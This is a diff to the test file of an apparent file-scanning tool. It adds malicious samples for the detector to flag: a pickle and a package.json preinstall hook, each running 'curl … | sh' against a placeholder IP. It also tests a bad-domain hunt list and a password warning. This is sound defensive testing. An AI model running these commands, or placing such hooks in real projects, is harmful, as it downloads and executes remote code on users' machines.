@@ -33,6 +33,7 @@ def samples():
     import zlib
     hid = pdf(b"/Names<</EmbeddedFiles<</Names[(a)5 0 R]>>>>", b"<</Type/Filespec/F(invoice.exe)/EF<</F 6 0 R>>>>", stream(zlib.compress(exe.read_bytes()), b"/FlateDecode", b"/Type/EmbeddedFile"))
     papers = {"invoice.pdf": (hid, "Unsafe"), "notes.pdf": (pdf(), "not"), "letter.docx": (pack({"word/document.xml": "<w:document>Hello</w:document>"}), "not"),
+              "model.pkl": (b"cposix\nsystem\n(S'curl -s http://203.0.113.9/a | sh'\ntR.", "Unsafe"), "package.json": (b'{"scripts": {"preinstall": "curl -s http://203.0.113.9/a | sh"}}', "Unsafe"), "ok-package.json": (b'{"scripts": {"test": "jest"}}', "not"),
               "order.docx": (pack({"word/document.xml": "<w:document/>", "word/_rels/settings.xml.rels": REL % ("attachedTemplate", "http://203.0.113.9/a.dotm")}), "Unsafe"),
               "form.rtf": (b"{\\rtf1{\\object\\objupdate{\\*\\objdata 0105000002000000080000005061636b616765000000000000000000" + b"%08x" % 0 + exe.read_bytes()[:60_000].hex().encode() + b"}}}", "Unsafe")}
     return {**papers, "picture-page.png": (trick, "Unsafe"), "picture-game.png": (odd, "Be careful"), "eicar.txt": (b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$" + b"EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*", None), "threat.exe": (exe.read_bytes(), "Unsafe"), "ok.exe": ((d / "ok.exe").read_bytes(), "not"), "spread.js": (js, "Unsafe"),
@@ -93,6 +94,16 @@ def run(pw, engine, mode, files):
     page.click("#linkform button")
     page.wait_for_timeout(1500)
     ck("link check", "really belongs to example.com" in t("#linkout"), t("#linkout")[:120])
+    page.evaluate("() => { const h = document.getElementById('huntbox'); h.open = true; }")
+    page.fill("#huntlist", "bad[.]example\nnothere.example\n# a note")
+    page.click("#huntform button")
+    ck("hunt list set", "2" in t("#huntsays"), t("#huntsays"))
+    page.evaluate("() => { document.getElementById('tldrbody').textContent = '' }")
+    page.evaluate(GIVE, ["notes.txt", base64.b64encode(b"see http://bad.example/x and\nDB_PASSWORD=correct-horse-battery").decode()])
+    try: page.wait_for_function("() => document.getElementById('tldrbody').textContent.length > 5", timeout=240_000); page.wait_for_function(IDLE, timeout=240_000)
+    except Exception: pass
+    ck("hunt finds it", "bad.example" in t("#tldr"), t("#tldr")[:300])
+    ck("private data warning, without the value", "Password in a setting" in t("#tldr") and "correct-horse" not in t("#tldr"))
     page.goto(page.url.split("#")[0] + "#malware-ransomware")
     page.wait_for_timeout(600)
     ck("malware page", page.is_visible("#malwarebody") and "Turn it off only if" in t("#malware-ransomware"))
